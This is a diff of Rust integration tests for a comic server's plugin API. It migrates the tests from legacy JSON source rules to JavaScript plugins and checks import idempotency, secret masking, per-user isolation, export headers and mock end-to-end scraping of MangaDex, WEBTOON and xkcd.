@@ -1,12 +1,12 @@
 use super::*;
 
 #[tokio::test]
-async fn ensure_comic_schema_migrates_legacy_db_without_comic_sources_preserving_data() {
+async fn ensure_comic_schema_preserves_existing_series_and_initializes_user_plugins() {
     let tmp = TempDir::new().unwrap();
     let db_path = tmp.path().join("legacy_migrate.db");
     let db_url = format!("sqlite:{}", db_path.display());
 
-    // 1. Initialize legacy schema WITHOUT ComicSourceRecordModel
+    // 1. Initialize comic schema and insert a series row
     {
         let mut legacy_models = ModelSet::new();
         register_core_models(&mut legacy_models);
@@ -76,7 +76,7 @@ async fn ensure_comic_schema_migrates_legacy_db_without_comic_sources_preserving
     assert_eq!(series_rows.len(), 1);
     assert_eq!(series_rows[0].title, "Existing Series");
 
-    // Verify comic_sources table is now usable
+    // Verify user_plugins-backed comic source repository is usable
     let repo = crate::infra::persistence::repositories::ToastyComicSourceRepository::new(db);
     assert!(
         xmedia_source::crud::SourceRepository::list_all(&repo)
@@ -87,22 +87,67 @@ async fn ensure_comic_schema_migrates_legacy_db_without_comic_sources_preserving
 }
 
 #[tokio::test]
-async fn source_crud_idempotent_seed_import_authz_masking_and_login_action() {
+async fn source_crud_idempotent_import_authz_settings_masking_and_auth_contract() {
     let h = setup_test_harness(true).await;
 
-    // 1. Import verified testdata/online_sources.json twice (idempotent)
-    let seeds_raw = include_str!("../../testdata/online_sources.json");
+    // 0. Legacy JSON rule imports are rejected with 400 BAD_REQUEST
+    let (st_json, _) = json_request(
+        &h.app,
+        "POST",
+        "/api/v1/plugins/import?domain=comic",
+        &h.admin_token,
+        Some(serde_json::json!({
+            "raw_json": r#"[{"sourceName":"LegacyJsonComic","sourceUrl":"https://legacy.example"}]"#
+        })),
+    )
+    .await;
+    assert_eq!(st_json, StatusCode::BAD_REQUEST);
+
+    // 1. Import 3 standard Plugin v2 comic plugins twice (idempotent upsert)
+    let seed_plugins = vec![
+        r#"export default definePlugin({
+            id: "seed.comic.1",
+            name: "Seed Comic 1",
+            version: "1.0.0",
+            domain: "comic",
+            baseUrl: "https://seed1.comic.test",
+            async search() { return []; },
+            async getChapters() { return []; },
+            async getPages() { return []; }
+        });"#,
+        r#"export default definePlugin({
+            id: "seed.comic.2",
+            name: "Seed Comic 2",
+            version: "1.0.0",
+            domain: "comic",
+            baseUrl: "https://seed2.comic.test",
+            async search() { return []; },
+            async getChapters() { return []; },
+            async getPages() { return []; }
+        });"#,
+        r#"export default definePlugin({
+            id: "seed.comic.3",
+            name: "Seed Comic 3",
+            version: "1.0.0",
+            domain: "comic",
+            baseUrl: "https://seed3.comic.test",
+            async search() { return []; },
+            async getChapters() { return []; },
+            async getPages() { return []; }
+        });"#,
+    ];
+
     let (st1, b1) = json_request(
         &h.app,
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.admin_token,
-        Some(serde_json::json!({ "raw_json": seeds_raw })),
+        Some(serde_json::json!({ "sources": seed_plugins })),
     )
     .await;
     assert_eq!(st1, StatusCode::OK);
     let rep1: serde_json::Value = serde_json::from_slice(&b1).unwrap();
-    assert_eq!(rep1["imported_count"], 5);
+    assert_eq!(rep1["imported_count"], 3);
     assert_eq!(rep1["updated_count"], 0);
 
     let (st2, b2) = json_request(
@@ -110,74 +155,127 @@ async fn source_crud_idempotent_seed_import_authz_masking_and_login_action() {
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.admin_token,
-        Some(serde_json::json!({ "raw_json": seeds_raw })),
+        Some(serde_json::json!({ "sources": seed_plugins })),
     )
     .await;
     assert_eq!(st2, StatusCode::OK);
     let rep2: serde_json::Value = serde_json::from_slice(&b2).unwrap();
     assert_eq!(rep2["imported_count"], 0);
-    assert_eq!(rep2["updated_count"], 5);
+    assert_eq!(rep2["updated_count"], 3);
 
-    // 2. Import a login-capable source with sensitive loginInfo + variable
-    let custom_source = serde_json::json!({
-        "sourceName": "Auth Comic",
-        "sourceUrl": "https://auth-comic.test",
-        "sourceGroup": "Private",
-        "sourceType": 2,
-        "loginUrl": "@js:cookie.setCookie('https://auth-comic.test','sid=xyz');'logged-in:' + (result.user || '');",
-        "loginUi": "[{\"name\":\"user\",\"type\":\"text\"},{\"name\":\"password\",\"type\":\"password\"}]",
-        "ruleSearch": { "bookList": "$.items[*]", "name": "$.t", "bookUrl": "$.u" }
-    });
+    // 2. Import an auth + settings comic plugin with secret password masking
+    let custom_plugin = r#"export default definePlugin({
+        id: "auth.comic",
+        name: "Auth Comic",
+        version: "1.0.0",
+        domain: "comic",
+        baseUrl: "https://auth-comic.test",
+        group: "Private",
+        settings: [
+            { key: "user", label: "User", type: "text" },
+            { key: "password", label: "Password", type: "password" }
+        ],
+        auth: {
+            password: {
+                async login(ctx, { username, password }) {
+                    ctx.cookies.set("https://auth-comic.test", "sid=" + username);
+                    ctx.storage.set("vip_token", "tok_" + password);
+                    return {
+                        ok: true,
+                        message: "ok",
+                        profile: { loggedIn: true, userId: username, nickname: username }
+                    };
+                }
+            },
+            async getProfile(ctx) {
+                const sid = ctx.cookies.get("https://auth-comic.test", "sid");
+                const tok = ctx.storage.get("vip_token");
+                return {
+                    loggedIn: Boolean(sid),
+                    userId: ctx.settings.user || sid || "",
+                    vipLabel: tok,
+                    message: (ctx.settings.password || "") + "|" + sid
+                };
+            }
+        },
+        async search() { return []; },
+        async getChapters() { return []; },
+        async getPages() { return []; }
+    });"#;
     let (st_imp, b_imp) = json_request(
         &h.app,
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.admin_token,
-        Some(serde_json::json!({ "raw_json": custom_source.to_string() })),
+        Some(serde_json::json!({ "content": custom_plugin })),
     )
     .await;
     assert_eq!(st_imp, StatusCode::OK);
     let imp_val: serde_json::Value = serde_json::from_slice(&b_imp).unwrap();
     let auth_id = imp_val["sources"][0]["id"].as_str().unwrap().to_string();
 
-    // Run login-action with login_info & secret password
+    // Update settings with secret password -> returned summary masks secret
+    let (st_set1, b_set1) = json_request(
+        &h.app,
+        "PUT",
+        &format!("/api/v1/plugins/{auth_id}/settings"),
+        &h.admin_token,
+        Some(serde_json::json!({
+            "values": { "user": "alice", "password": "top-secret-password" }
+        })),
+    )
+    .await;
+    assert_eq!(st_set1, StatusCode::OK);
+    let set1_val: serde_json::Value = serde_json::from_slice(&b_set1).unwrap();
+    assert_eq!(set1_val["settings_values"]["user"], "alice");
+    assert_eq!(set1_val["settings_values"]["password"], "••••••••");
+
+    // Run password_login auth action -> sets cookie & storage
     let (st_login, b_login) = json_request(
         &h.app,
         "POST",
-        &format!("/api/v1/plugins/{auth_id}/login-action"),
+        &format!("/api/v1/plugins/{auth_id}/auth"),
         &h.admin_token,
         Some(serde_json::json!({
-            "login_info": { "user": "alice", "password": "top-secret-password" },
-            "action": "source.setVariable('vip_token_123');'ok'"
+            "action": "password_login",
+            "username": "xyz",
+            "password": "vip_123"
         })),
     )
     .await;
     assert_eq!(st_login, StatusCode::OK);
     let login_val: serde_json::Value = serde_json::from_slice(&b_login).unwrap();
-    assert_eq!(login_val["result"], "ok");
-    assert_eq!(login_val["source"]["login_info"]["user"], "alice");
-    assert_eq!(login_val["source"]["login_info"]["password"], "••••••••");
-    assert_eq!(login_val["source"]["variable_preview"], "vip_token_123");
+    assert_eq!(login_val["ok"], true);
     assert_eq!(
         login_val["source"]["cookie_hosts"],
         serde_json::json!(["auth-comic.test"])
     );
 
     // Re-submit masked placeholder -> preserves secret instead of overwriting
-    let (st_login2, b_login2) = json_request(
+    let (st_set2, _) = json_request(
         &h.app,
-        "POST",
-        &format!("/api/v1/plugins/{auth_id}/login-action"),
+        "PUT",
+        &format!("/api/v1/plugins/{auth_id}/settings"),
         &h.admin_token,
         Some(serde_json::json!({
-            "login_info": { "user": "alice", "password": "••••••••" },
-            "action": "source.getLoginInfoMap().password"
+            "values": { "user": "alice", "password": "••••••••" }
         })),
     )
     .await;
-    assert_eq!(st_login2, StatusCode::OK);
-    let login_val2: serde_json::Value = serde_json::from_slice(&b_login2).unwrap();
-    assert_eq!(login_val2["result"], "top-secret-password");
+    assert_eq!(st_set2, StatusCode::OK);
+
+    let (st_prof, b_prof) = json_request(
+        &h.app,
+        "POST",
+        &format!("/api/v1/plugins/{auth_id}/auth"),
+        &h.admin_token,
+        Some(serde_json::json!({ "action": "status" })),
+    )
+    .await;
+    assert_eq!(st_prof, StatusCode::OK);
+    let prof_val: serde_json::Value = serde_json::from_slice(&b_prof).unwrap();
+    assert_eq!(prof_val["profile"]["message"], "top-secret-password|xyz");
+    assert_eq!(prof_val["profile"]["vip_label"], "tok_vip_123");
 
     // 3. Disable Auth Comic and verify strict per-user plugin & runtime-state isolation
     let (st_patch, b_patch) = json_request(
@@ -194,21 +292,36 @@ async fn source_crud_idempotent_seed_import_authz_masking_and_login_action() {
     assert_eq!(patch_val["group_name"], "UpdatedGroup");
     assert_eq!(patch_val["weight"], 77);
 
-    // Verify export updates the canonical sourceGroup key
-    let (st_exp, b_exp) = json_request(
-        &h.app,
-        "GET",
-        &format!("/api/v1/plugins/{auth_id}/export"),
-        &h.admin_token,
-        None,
-    )
-    .await;
-    assert_eq!(st_exp, StatusCode::OK);
-    let exp_json: serde_json::Value = serde_json::from_slice(&b_exp).unwrap();
-    assert_eq!(exp_json["sourceGroup"], "UpdatedGroup");
-    assert_eq!(exp_json["enabled"], false);
+    // Verify export returns raw JS with application/javascript + nosniff
+    let exp_resp = h
+        .app
+        .clone()
+        .oneshot(
+            Request::builder()
+                .uri(format!("/api/v1/plugins/{auth_id}/export"))
+                .header(header::AUTHORIZATION, format!("Bearer {}", h.admin_token))
+                .body(Body::empty())
+                .unwrap(),
+        )
+        .await
+        .unwrap();
+    assert_eq!(exp_resp.status(), StatusCode::OK);
+    assert_eq!(
+        exp_resp.headers().get(header::CONTENT_TYPE).unwrap(),
+        "application/javascript; charset=utf-8"
+    );
+    assert_eq!(
+        exp_resp
+            .headers()
+            .get(header::X_CONTENT_TYPE_OPTIONS)
+            .unwrap(),
+        "nosniff"
+    );
+    let exp_bytes = to_bytes(exp_resp.into_body(), 1024 * 1024).await.unwrap();
+    let exp_text = String::from_utf8(exp_bytes.to_vec()).unwrap();
+    assert!(exp_text.contains("definePlugin"));
 
-    // Admin GET /api/v1/plugins?domain=comic sees all 6 (including disabled Auth Comic)
+    // Admin GET /api/v1/plugins?domain=comic sees all 4 (including disabled Auth Comic)
     let (st_adm_list, b_adm_list) = json_request(
         &h.app,
         "GET",
@@ -219,7 +332,7 @@ async fn source_crud_idempotent_seed_import_authz_masking_and_login_action() {
     .await;
     assert_eq!(st_adm_list, StatusCode::OK);
     let adm_list: Vec<serde_json::Value> = serde_json::from_slice(&b_adm_list).unwrap();
-    assert_eq!(adm_list.len(), 6);
+    assert_eq!(adm_list.len(), 4);
 
     // Member GET /api/v1/plugins initially sees [] (no cross-user sharing from admin)
     let (st_mem_list, b_mem_list) = json_request(
@@ -244,21 +357,20 @@ async fn source_crud_idempotent_seed_import_authz_masking_and_login_action() {
         ),
         ("DELETE", format!("/api/v1/plugins/{auth_id}"), None),
         ("GET", format!("/api/v1/plugins/{auth_id}/export"), None),
-        ("GET", format!("/api/v1/plugins/{auth_id}/variable"), None),
+        (
+            "PUT",
+            format!("/api/v1/plugins/{auth_id}/settings"),
+            Some(serde_json::json!({"values":{}})),
+        ),
         (
             "POST",
-            format!("/api/v1/plugins/{auth_id}/login-action"),
-            Some(serde_json::json!({"login_info":{}})),
+            format!("/api/v1/plugins/{auth_id}/auth"),
+            Some(serde_json::json!({"action":"status"})),
         ),
         (
             "POST",
             format!("/api/v1/plugins/{auth_id}/test"),
             Some(serde_json::json!({"mode":"search"})),
-        ),
-        (
-            "POST",
-            "/api/v1/plugins/export-batch?domain=comic".to_string(),
-            Some(serde_json::json!({"ids":[auth_id]})),
         ),
         (
             "POST",
@@ -313,13 +425,13 @@ async fn source_crud_idempotent_seed_import_authz_masking_and_login_action() {
     let proxy_resp = h.app.clone().oneshot(proxy_req).await.unwrap();
     assert_eq!(proxy_resp.status(), StatusCode::NOT_FOUND);
 
-    // Member imports the same JSON rule -> receives a distinct id with isolated runtime state
+    // Member imports the same JS plugin -> receives a distinct id with isolated runtime state
     let (st_mem_imp, b_mem_imp) = json_request(
         &h.app,
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.member_token,
-        Some(serde_json::json!({ "raw_json": custom_source.to_string() })),
+        Some(serde_json::json!({ "content": custom_plugin })),
     )
     .await;
     assert_eq!(st_mem_imp, StatusCode::OK);
@@ -330,82 +442,55 @@ async fn source_crud_idempotent_seed_import_authz_masking_and_login_action() {
         .unwrap()
         .to_string();
     assert_ne!(mem_auth_id, auth_id);
-    assert!(
-        mem_imp_val["sources"][0]["login_info"]
-            .as_object()
-            .unwrap()
-            .is_empty()
-    );
+    assert!(mem_imp_val["sources"][0]["settings_values"]["user"].is_null());
+    assert_eq!(mem_imp_val["sources"][0]["settings_values"]["password"], "");
     assert!(
         mem_imp_val["sources"][0]["cookie_hosts"]
             .as_array()
             .unwrap()
             .is_empty()
     );
-    assert_eq!(mem_imp_val["sources"][0]["variable_preview"], "");
 
-    // Member mutates their own variable/cookies/login_info without affecting admin's
-    let (st_mem_login, b_mem_login) = json_request(
+    // Member mutates their own settings & auth without affecting admin's
+    let (st_mem_set, _) = json_request(
         &h.app,
-        "POST",
-        &format!("/api/v1/plugins/{mem_auth_id}/login-action"),
+        "PUT",
+        &format!("/api/v1/plugins/{mem_auth_id}/settings"),
         &h.member_token,
         Some(serde_json::json!({
-            "login_info": { "user": "bob", "password": "bob-secret-password" },
-            "action": "cookie.setCookie('https://auth-comic.test','sid=bob_sid');source.setVariable('bob_token_456');'bob-ok'"
+            "values": { "user": "bob", "password": "bob-secret-password" }
+        })),
+    )
+    .await;
+    assert_eq!(st_mem_set, StatusCode::OK);
+
+    let (st_mem_login, _) = json_request(
+        &h.app,
+        "POST",
+        &format!("/api/v1/plugins/{mem_auth_id}/auth"),
+        &h.member_token,
+        Some(serde_json::json!({
+            "action": "password_login",
+            "username": "bob_sid",
+            "password": "bob_456"
         })),
     )
     .await;
     assert_eq!(st_mem_login, StatusCode::OK);
-    let mem_login_val: serde_json::Value = serde_json::from_slice(&b_mem_login).unwrap();
-    assert_eq!(mem_login_val["result"], "bob-ok");
-    assert_eq!(mem_login_val["source"]["login_info"]["user"], "bob");
-    assert_eq!(mem_login_val["source"]["variable_preview"], "bob_token_456");
 
-    // Admin variable, login_info, cookies, export-batch, reorder, batch, delete remain completely isolated
-    let (st_var, b_var) = json_request(
-        &h.app,
-        "GET",
-        &format!("/api/v1/plugins/{auth_id}/variable"),
-        &h.admin_token,
-        None,
-    )
-    .await;
-    assert_eq!(st_var, StatusCode::OK);
-    let var_json: serde_json::Value = serde_json::from_slice(&b_var).unwrap();
-    assert_eq!(var_json["variable"], "vip_token_123");
-
+    // Admin settings, cookies, storage, reorder, batch, delete remain completely isolated
     let (st_adm_chk, b_adm_chk) = json_request(
         &h.app,
         "POST",
-        &format!("/api/v1/plugins/{auth_id}/login-action"),
+        &format!("/api/v1/plugins/{auth_id}/auth"),
         &h.admin_token,
-        Some(serde_json::json!({
-            "login_info": { "user": "alice", "password": "••••••••" },
-            "action": "JSON.stringify({u:source.getLoginInfoMap().user,p:source.getLoginInfoMap().password,c:cookie.getCookie('https://auth-comic.test')})"
-        })),
+        Some(serde_json::json!({ "action": "status" })),
     )
     .await;
     assert_eq!(st_adm_chk, StatusCode::OK);
     let adm_chk_val: serde_json::Value = serde_json::from_slice(&b_adm_chk).unwrap();
-    let adm_inner: serde_json::Value =
-        serde_json::from_str(adm_chk_val["result"].as_str().unwrap()).unwrap();
-    assert_eq!(adm_inner["u"], "alice");
-    assert_eq!(adm_inner["p"], "top-secret-password");
-    assert!(adm_inner["c"].as_str().unwrap().contains("sid=xyz"));
-    assert!(!adm_inner["c"].as_str().unwrap().contains("bob_sid"));
-
-    let (st_eb, b_eb) = json_request(
-        &h.app,
-        "POST",
-        "/api/v1/plugins/export-batch?domain=comic",
-        &h.admin_token,
-        Some(serde_json::json!({ "ids": [auth_id] })),
-    )
-    .await;
-    assert_eq!(st_eb, StatusCode::OK);
-    let eb_arr: Vec<serde_json::Value> = serde_json::from_slice(&b_eb).unwrap();
-    assert_eq!(eb_arr.len(), 1);
+    assert_eq!(adm_chk_val["profile"]["message"], "top-secret-password|xyz");
+    assert_eq!(adm_chk_val["profile"]["vip_label"], "tok_vip_123");
 
     let (st_reord, _) = json_request(
         &h.app,
@@ -635,26 +720,6 @@ async fn mock_mangadex_webtoon_xkcd_full_e2e_replay_and_test_modes() {
             }),
         )
         .route(
-            "/en/originals",
-            get(|| async {
-                Response::builder()
-                    .status(StatusCode::OK)
-                    .header("content-type", "text/html")
-                    .body(Body::from(
-                        r#"<ul class="webtoon_list">
-                            <li>
-                                <a href="/en/fantasy/tog/list?title_no=8136">
-                                    <img src="/wt/cover.jpg">
-                                    <p class="title">Originals ToG</p>
-                                    <p class="genre">Fantasy</p>
-                                </a>
-                            </li>
-                        </ul>"#,
-                    ))
-                    .unwrap()
-            }),
-        )
-        .route(
             "/en/fantasy/tog/list",
             get(|Query(q): Query<WebtoonListQuery>| async move {
                 if q.sort.is_none() {
@@ -803,32 +868,181 @@ async fn mock_mangadex_webtoon_xkcd_full_e2e_replay_and_test_modes() {
     });
     let base = format!("http://{addr}");
 
-    // Rewrite seed URLs to our local mock server while keeping exact rule expressions!
-    let seeds_raw = include_str!("../../testdata/online_sources.json")
-        .replace("https://api.mangadex.org", &base)
-        .replace("https://uploads.mangadex.org", &base)
-        .replace("https://www.webtoons.com/", &format!("{base}/"))
-        .replace("https://www.webtoons.com", &base)
-        .replace("https://xkcd.com/", &format!("{base}/"))
-        .replace("https://xkcd.com", &base);
+    let md_plugin = format!(
+        r#"export default definePlugin({{
+            id: "mangadex.en",
+            name: "MangaDex EN",
+            version: "2.0.0",
+            domain: "comic",
+            baseUrl: "{base}",
+            readingDirection: "rtl",
+            headers: {{ "User-Agent": "xmedia/0.1.0", "accept": "application/json" }},
+            mediaHeaders: {{ "User-Agent": "xmedia/0.1.0" }},
+            exploreCategories: [
+                {{ title: "Popular", id: "popular" }},
+                {{ title: "Latest", id: "latest" }},
+                {{ title: "Top Rated", id: "top" }}
+            ],
+            parseList(res) {{
+                const data = (res.json() || {{}}).data || [];
+                return data.map(m => {{
+                    const alt = ((m.attributes || {{}}).altTitles || []).find(a => a.en);
+                    const title = (alt && alt.en) || (m.attributes.title && m.attributes.title["ja-ro"]) || "";
+                    const authorRel = (m.relationships || []).find(r => r.type === "author");
+                    return {{
+                        title,
+                        author: (authorRel && authorRel.attributes && authorRel.attributes.name) || "",
+                        comicUrl: "{base}/manga/" + m.id
+                    }};
+                }});
+            }},
+            async search(ctx, {{ keyword, page }}) {{
+                const offset = ((page || 1) - 1) * 20;
+                const res = ctx.http.get("{base}/manga", {{ query: {{ title: keyword, offset }} }});
+                return this.parseList(res);
+            }},
+            async explore(ctx, {{ page }}) {{
+                const offset = ((page || 1) - 1) * 20;
+                const res = ctx.http.get("{base}/manga", {{ query: {{ offset }} }});
+                return this.parseList(res);
+            }},
+            async getDetail(ctx, {{ comicUrl }}) {{
+                const d = (ctx.http.get(comicUrl).json() || {{}}).data || {{}};
+                const authorRel = (d.relationships || []).find(r => r.type === "author");
+                return {{
+                    title: (d.attributes && d.attributes.title && d.attributes.title["ja-ro"]) || "Manga",
+                    author: (authorRel && authorRel.attributes && authorRel.attributes.name) || "",
+                    intro: (d.attributes && d.attributes.description && d.attributes.description.en) || "",
+                    tocUrl: "{base}/manga/" + d.id + "/feed",
+                    readingDirection: "rtl"
+                }};
+            }},
+            async getChapters(ctx, {{ tocUrl }}) {{
+                const out = [];
+                let offset = 0;
+                while (true) {{
+                    const j = ctx.http.get(tocUrl, {{ query: {{ offset }} }}).json() || {{}};
+                    for (const c of (j.data || [])) {{
+                        const a = c.attributes || {{}};
+                        if (a.externalUrl) continue;
+                        const label = "Vol." + (a.volume || "1") + " Ch." + (a.chapter || "0") + (a.title ? " " + a.title : "");
+                        out.push({{ title: label, url: "{base}/at-home/server/" + c.id }});
+                    }}
+                    offset += (j.limit || 100);
+                    if (!j.total || offset >= j.total) break;
+                }}
+                return out;
+            }},
+            async getPages(ctx, {{ chapterUrl }}) {{
+                ctx.log("fetching mangadex pages");
+                const j = ctx.http.get(chapterUrl).json() || {{}};
+                const ch = j.chapter || {{}};
+                return (ch.dataSaver || []).map(f => j.baseUrl + "/data-saver/" + ch.hash + "/" + f);
+            }}
+        }});"#
+    );
 
-    // Note: WEBTOON Referer inside header/imageHeader was replaced above; restore exact Referer header value
-    // so the mock server checks exact "https://www.webtoons.com/"!
-    let mut seed_arr: Vec<serde_json::Value> = serde_json::from_str(&seeds_raw).unwrap();
-    for item in &mut seed_arr {
-        if item["sourceName"]
-            .as_str()
-            .is_some_and(|n| n.starts_with("WEBTOON"))
-        {
-            item["header"] = serde_json::Value::String(
-                "{\"User-Agent\":\"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36\",\"Referer\":\"https://www.webtoons.com/\"}".into(),
-            );
-            item["imageHeader"] = serde_json::Value::String(
-                "{\"User-Agent\":\"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36\",\"Referer\":\"https://www.webtoons.com/\"}".into(),
-            );
-        }
-    }
-    let rewritten_json = serde_json::to_string(&seed_arr).unwrap();
+    let wt_plugin = format!(
+        r#"export default definePlugin({{
+            id: "webtoon.en",
+            name: "WEBTOON EN",
+            version: "2.0.0",
+            domain: "comic",
+            baseUrl: "{base}",
+            readingDirection: "webtoon",
+            headers: {{
+                "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/126.0.0.0",
+                "Referer": "https://www.webtoons.com/"
+            }},
+            mediaHeaders: {{
+                "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/126.0.0.0",
+                "Referer": "https://www.webtoons.com/"
+            }},
+            async search(ctx, {{ keyword }}) {{
+                const html = ctx.http.get("{base}/en/search", {{ query: {{ keyword }} }}).text;
+                return ctx.html.selectList(html, "ul.webtoon_list li").map(li => ({{
+                    title: ctx.html.selectText(li, "p.title@text"),
+                    author: ctx.html.selectText(li, "p.author@text"),
+                    comicUrl: ctx.html.selectText(li, "a@href", "{base}")
+                }}));
+            }},
+            async getDetail(ctx, {{ comicUrl }}) {{
+                const html = ctx.http.get(comicUrl).text;
+                return {{
+                    title: ctx.html.selectText(html, "h1.subj@text"),
+                    author: ctx.html.selectText(html, "div.author_area@ownText").trim(),
+                    intro: ctx.html.selectText(html, "p.summary@text"),
+                    tocUrl: comicUrl + (comicUrl.includes("?") ? "&" : "?") + "sort=oldest",
+                    readingDirection: "webtoon"
+                }};
+            }},
+            async getChapters(ctx, {{ tocUrl }}) {{
+                const chapters = [];
+                let url = tocUrl;
+                const seen = new Set();
+                while (url && !seen.has(url)) {{
+                    seen.add(url);
+                    const html = ctx.http.get(url).text;
+                    for (const li of ctx.html.selectList(html, "ul#_listUl li._episodeItem")) {{
+                        chapters.push({{
+                            title: ctx.html.selectText(li, "span.subj span@text"),
+                            url: ctx.html.selectText(li, "a@href", "{base}")
+                        }});
+                    }}
+                    const next = ctx.html.selectText(html, "div.paginate a[aria-current=true] + a@href", "{base}");
+                    url = next || "";
+                }}
+                return chapters;
+            }},
+            async getPages(ctx, {{ chapterUrl }}) {{
+                const html = ctx.http.get(chapterUrl).text;
+                return ctx.html.selectList(html, "div#_imageList img._images").map(img =>
+                    ctx.html.selectText(img, "img@data-url", "{base}")
+                );
+            }}
+        }});"#
+    );
+
+    let xkcd_plugin = format!(
+        r##"export default definePlugin({{
+            id: "xkcd.en",
+            name: "xkcd",
+            version: "2.0.0",
+            domain: "comic",
+            baseUrl: "{base}",
+            checkKeyword: "Plate",
+            exploreCategories: [{{ title: "Archive", id: "archive" }}],
+            async search(ctx, {{ keyword }}) {{
+                const html = ctx.http.get("{base}/archive/").text;
+                const kw = (keyword || "").toLowerCase();
+                return ctx.html.selectList(html, "a[href]").map(a => ({{
+                    title: ctx.html.selectText(a, "a@text"),
+                    comicUrl: ctx.html.selectText(a, "a@href", "{base}").replace(/\/$/, "") + "/info.0.json"
+                }})).filter(x => x.title.toLowerCase().includes(kw));
+            }},
+            async explore(ctx) {{
+                return this.search(ctx, {{ keyword: "", page: 1 }});
+            }},
+            async getDetail(ctx, {{ comicUrl }}) {{
+                const j = ctx.http.get(comicUrl).json() || {{}};
+                return {{
+                    title: j.safe_title || "",
+                    intro: j.alt || "",
+                    tocUrl: comicUrl
+                }};
+            }},
+            async getChapters(ctx, {{ tocUrl }}) {{
+                const j = ctx.http.get(tocUrl).json() || {{}};
+                return [{{ title: "#" + j.num + " " + j.safe_title, url: tocUrl }}];
+            }},
+            async getPages(ctx, {{ chapterUrl }}) {{
+                const j = ctx.http.get(chapterUrl).json() || {{}};
+                return j.img ? [j.img] : [];
+            }}
+        }});"##
+    );
+
+    let all_plugins = vec![md_plugin, wt_plugin, xkcd_plugin];
 
     let h = setup_test_harness(true).await;
     let (st_adm_imp, b_adm_imp) = json_request(
@@ -836,28 +1050,28 @@ async fn mock_mangadex_webtoon_xkcd_full_e2e_replay_and_test_modes() {
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.admin_token,
-        Some(serde_json::json!({ "raw_json": rewritten_json.clone() })),
+        Some(serde_json::json!({ "sources": all_plugins })),
     )
     .await;
     assert_eq!(st_adm_imp, StatusCode::OK);
     let adm_imp_val: serde_json::Value = serde_json::from_slice(&b_adm_imp).unwrap();
     let adm_sources = adm_imp_val["sources"].as_array().unwrap();
     let adm_md_id = adm_sources[0]["id"].as_str().unwrap().to_string();
-    let adm_xkcd_id = adm_sources[4]["id"].as_str().unwrap().to_string();
+    let adm_xkcd_id = adm_sources[2]["id"].as_str().unwrap().to_string();
 
     let (st_imp, b_imp) = json_request(
         &h.app,
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.member_token,
-        Some(serde_json::json!({ "raw_json": rewritten_json })),
+        Some(serde_json::json!({ "sources": all_plugins })),
     )
     .await;
     assert_eq!(st_imp, StatusCode::OK);
     let imp_val: serde_json::Value = serde_json::from_slice(&b_imp).unwrap();
     let sources = imp_val["sources"].as_array().unwrap();
     let md_id = sources[0]["id"].as_str().unwrap().to_string();
-    let wt_id = sources[2]["id"].as_str().unwrap().to_string();
+    let wt_id = sources[1]["id"].as_str().unwrap().to_string();
     assert_ne!(md_id, adm_md_id);
 
     // 1. MangaDex EN full E2E
@@ -899,7 +1113,6 @@ async fn mock_mangadex_webtoon_xkcd_full_e2e_replay_and_test_modes() {
     assert_eq!(st_det, StatusCode::OK);
     let md_det: serde_json::Value = serde_json::from_slice(&b_det).unwrap();
     assert_eq!(md_det["detail"]["reading_direction"], "rtl");
-    // External chapter was filtered out; 2 paginated chapters remain
     assert_eq!(md_det["chapters"].as_array().unwrap().len(), 2);
     assert_eq!(md_det["chapters"][0]["title"], "Vol.1 Ch.1 Moving");
     assert_eq!(md_det["chapters"][1]["title"], "Vol.1 Ch.2");
@@ -953,6 +1166,10 @@ async fn mock_mangadex_webtoon_xkcd_full_e2e_replay_and_test_modes() {
         .unwrap();
     assert_eq!(px_resp.status(), StatusCode::OK);
     assert_eq!(
+        px_resp.headers().get(header::CONTENT_TYPE).unwrap(),
+        "image/png"
+    );
+    assert_eq!(
         px_resp
             .headers()
             .get(header::X_CONTENT_TYPE_OPTIONS)
@@ -960,7 +1177,7 @@ async fn mock_mangadex_webtoon_xkcd_full_e2e_replay_and_test_modes() {
         "nosniff"
     );
 
-    // 2. WEBTOON EN full E2E (ownText author, sort=oldest, paginate nextTocUrl, #_imageList@data-url, Referer image-proxy)
+    // 2. WEBTOON EN full E2E (ownText author, sort=oldest, paginate chapters, #_imageList@data-url, Referer image-proxy)
     let (st_ws, b_ws) = json_request(
         &h.app,
         "POST",
@@ -1005,7 +1222,7 @@ async fn mock_mangadex_webtoon_xkcd_full_e2e_replay_and_test_modes() {
     assert_eq!(wt_pg["pages"].as_array().unwrap().len(), 2);
     let wt_proxy_url = wt_pg["pages"][0]["proxy_url"].as_str().unwrap();
 
-    // Image proxy injects Referer from imageHeader -> 200 image/jpeg!
+    // Image proxy injects Referer from mediaHeaders -> 200 image/jpeg!
     let wt_px_resp = h
         .app
         .clone()
@@ -1099,7 +1316,8 @@ async fn mock_mangadex_webtoon_xkcd_full_e2e_replay_and_test_modes() {
     )
     .await;
     assert_eq!(st_adm_pg, StatusCode::OK);
-    let _: serde_json::Value = serde_json::from_slice(&b_adm_pg).unwrap();
+    let adm_pg: serde_json::Value = serde_json::from_slice(&b_adm_pg).unwrap();
+    assert!(!adm_pg["diagnostics"]["logs"].as_array().unwrap().is_empty());
 
     // Non-admin logs must always be empty
     assert!(md_pg["diagnostics"]["logs"].as_array().unwrap().is_empty());
@@ -1115,17 +1333,23 @@ async fn image_proxy_ssrf_svg_html_and_16mib_cap_and_search_error_isolation() {
         v.resize(9 * 1024 * 1024, 0u8);
         v
     };
+    let png_over_16mib = {
+        let mut v = png.clone();
+        v.resize(16 * 1024 * 1024 + 64, 0u8);
+        v
+    };
+    let png_ok = png.clone();
 
     let mock_app = Router::new()
         .route(
             "/ok.png",
             get(move || {
-                let bytes = png.clone();
+                let b = png_ok.clone();
                 async move {
                     Response::builder()
                         .status(StatusCode::OK)
                         .header("content-type", "image/png")
-                        .body(Body::from(bytes))
+                        .body(Body::from(b))
                         .unwrap()
                 }
             }),
